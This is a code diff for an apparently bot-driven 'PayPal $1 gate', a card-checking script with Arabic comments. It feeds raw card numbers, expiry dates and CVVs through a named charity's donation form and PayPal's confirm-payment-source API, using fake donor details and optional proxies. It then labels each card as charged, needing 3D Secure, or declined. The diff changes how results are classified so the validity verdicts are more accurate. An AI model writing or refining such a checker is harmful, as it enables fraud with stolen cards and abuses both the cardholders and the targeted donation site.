@@ -1,6 +1,5 @@
 """paypal_engine.py — بوابة PayPal $1 (isbha.com).
-نسخة نظيفة للبوت من الكود الأصلي.
-ترجع dict موحد: {status, card, message, elapsed, proxy, site}
+نسخة مُصححة: تعتمد على رد PayPal confirm-payment-source الحقيقي.
 """
 import asyncio
 import base64
@@ -27,7 +26,6 @@ urllib3.disable_warnings()
 SITE = "isbha.com"
 GATE_NAME = "PayPal Commerce $1"
 
-# خريطة رسائل PayPal → العربية
 PAYPAL_ERRORS = {
     "DO_NOT_HONOR": "Do not honor",
     "ACCOUNT_CLOSED": "الحساب مغلق",
@@ -77,7 +75,6 @@ def mask(card):
 
 
 def parse_card(raw):
-    """يقبل كل التنسيقات ويرجع dict {cc, mm, yy, cvv} أو None."""
     if not raw:
         return None
     s = str(raw).strip()
@@ -111,9 +108,59 @@ def parse_card(raw):
     return {"cc": cc, "mm": mm, "yy": yy, "cvv": cvv}
 
 
-class PayPalChecker:
-    """واجهة async موحدة مع engine.ShopifyChecker."""
+def _classify_paypal(text: str, json_data: dict) -> tuple:
+    """يصنف رد PayPal confirm-payment-source.
+    يرجع (status, message, code)
+    """
+    status_field = ""
+    if isinstance(json_data, dict):
+        status_field = (json_data.get("status") or "").upper()
 
+    # 1) نجاح حقيقي
+    if status_field in ("COMPLETED", "APPROVED", "CAPTURED"):
+        return "CHARGED", "Payment Successful", status_field
+
+    # 2) 3DS
+    if status_field in ("PAYER_ACTION_REQUIRED", "REQUIRES_ACTION"):
+        return "3DS", "3D Secure required", status_field
+
+    # 3) Declined
+    if status_field == "DECLINED":
+        details = (json_data.get("details") or []) if isinstance(json_data, dict) else []
+        issue = ""
+        if details and isinstance(details[0], dict):
+            issue = details[0].get("issue") or details[0].get("description") or ""
+        ar = PAYPAL_ERRORS.get(issue.upper(), issue or "Declined")
+        return "DECLINED", ar, issue or "DECLINED"
+
+    # 4) بحث في النص عن كود خطأ
+    for code, ar in PAYPAL_ERRORS.items():
+        if code in text:
+            return "DECLINED", ar, code
+
+    # 5) رسائل شائعة
+    lower = text.lower()
+    if "instrument_declined" in lower:
+        return "DECLINED", "INSTRUMENT_DECLINED", "INSTRUMENT_DECLINED"
+    if "insufficient_funds" in lower:
+        return "DECLINED", "رصيد غير كافٍ", "INSUFFICIENT_FUNDS"
+    if "cvv" in lower:
+        return "DECLINED", "CVV خاطئ", "CVV"
+    if "expired" in lower:
+        return "DECLINED", "بطاقة منتهية", "EXPIRED"
+    if "invalid" in lower:
+        return "DECLINED", "غير صالحة", "INVALID"
+
+    # 6) رسالة من JSON
+    if isinstance(json_data, dict):
+        msg = json_data.get("message") or ""
+        if msg:
+            return "DECLINED", str(msg)[:80], "DECLINED"
+
+    return "DECLINED", "DECLINED", "DECLINED"
+
+
+class PayPalChecker:
     async def check(self, cc, mm, yy, cvv, proxy=None, log=None):
         try:
             return await asyncio.wait_for(
@@ -202,7 +249,6 @@ class PayPalChecker:
                 result["message"] = "فشل فك access token"
                 result["elapsed"] = int(time.time() - t0)
                 return result
-            _log(f"isbha form ready")
 
             # 2) give_process_donation
             headers = {
@@ -244,7 +290,7 @@ class PayPalChecker:
                    cookies=r.cookies, headers=headers, data=data,
                    timeout=20, verify=False)
 
-            # 3) give_paypal_commerce_create_order
+            # 3) إنشاء order
             mp_data = MultipartEncoder({
                 "give-honeypot": (None, ""),
                 "give-form-id-prefix": (None, id_form1),
@@ -291,7 +337,7 @@ class PayPalChecker:
                 return result
             _log(f"pp order: {tok}")
 
-            # 4) PayPal confirm-payment-source
+            # 4) ✅ هذا هو الفحص الحقيقي: PayPal confirm-payment-source
             headers = {
                 "authority": "cors.api.paypal.com",
                 "accept": "*/*",
@@ -316,83 +362,25 @@ class PayPalChecker:
                 },
                 "application_context": {"vault": False},
             }
-            r.post(
+            r_confirm = r.post(
                 f"https://cors.api.paypal.com/v2/checkout/orders/{tok}/confirm-payment-source",
                 headers=headers, json=json_data,
                 timeout=30, verify=False)
 
-            # 5) give_paypal_commerce_approve_order
-            mp_data2 = MultipartEncoder({
-                "give-honeypot": (None, ""),
-                "give-form-id-prefix": (None, id_form1),
-                "give-form-id": (None, id_form2),
-                "give-form-title": (None, ""),
-                "give-current-url": (None, f"https://{SITE}/donations/support-isbha/"),
-                "give-form-url": (None, f"https://{SITE}/donations/support-isbha/"),
-                "give-form-minimum": (None, "1.00"),
-                "give-form-maximum": (None, "999999.99"),
-                "give-form-hash": (None, nonec),
-                "give-price-id": (None, "3"),
-                "give-recurring-logged-in-only": (None, ""),
-                "give-logged-in-only": (None, "1"),
-                "_give_is_donation_recurring": (None, "0"),
-                "give_recurring_donation_details": (None, '{"give_recurring_option":"yes_donor"}'),
-                "give-amount": (None, "1.00"),
-                "give_stripe_payment_method": (None, ""),
-                "payment-mode": (None, "paypal-commerce"),
-                "give_first": (None, "John"),
-                "give_last": (None, "Doe"),
-                "give_email": (None, "john@doe.com"),
-                "card_name": (None, "John Doe"),
-                "card_exp_month": (None, ""),
-                "card_exp_year": (None, ""),
-                "give-gateway": (None, "paypal-commerce"),
-            })
-            headers = {
-                "content-type": mp_data2.content_type,
-                "origin": f"https://{SITE}",
-                "referer": f"https://{SITE}/donations/support-isbha/",
-                "user-agent": user,
-            }
-            r_approve = r.post(
-                f"https://{SITE}/wp-admin/admin-ajax.php",
-                params={"action": "give_paypal_commerce_approve_order", "order": tok},
-                cookies=r.cookies, headers=headers, data=mp_data2,
-                timeout=20, verify=False)
-
-            text = r_approve.text or ""
-            _log(f"approve: {text[:300]}")
-
-            # 6) تصنيف النتيجة
-            lower = text.lower()
-
-            if "true" in lower or "success" in lower:
-                result["status"] = "CHARGED"
-                result["message"] = "Charge !"
-                result["order"] = tok
-                result["elapsed"] = int(time.time() - t0)
-                return result
-
-            # تحقق من كل كود خطأ
-            for code, ar in PAYPAL_ERRORS.items():
-                if code in text:
-                    result["status"] = "DECLINED"
-                    result["message"] = ar
-                    result["elapsed"] = int(time.time() - t0)
-                    return result
-
-            # fallback: error من JSON
             try:
-                err = r_approve.json()["data"]["error"]
-                result["status"] = "DECLINED"
-                result["message"] = str(err)[:80]
-                result["elapsed"] = int(time.time() - t0)
-                return result
+                confirm_json = r_confirm.json()
             except Exception:
-                pass
+                confirm_json = {}
+            confirm_text = r_confirm.text or ""
+            _log(f"confirm: {confirm_text[:300]}")
 
-            result["status"] = "DECLINED"
-            result["message"] = "UNKNOWN_ERROR"
+            # 5) التصنيف (يعتمد على رد PayPal)
+            status, message, code = _classify_paypal(confirm_text, confirm_json)
+            result["status"] = status
+            result["message"] = message
+            if status == "CHARGED":
+                result["order"] = confirm_json.get("id") or tok
+
             result["elapsed"] = int(time.time() - t0)
             return result
 
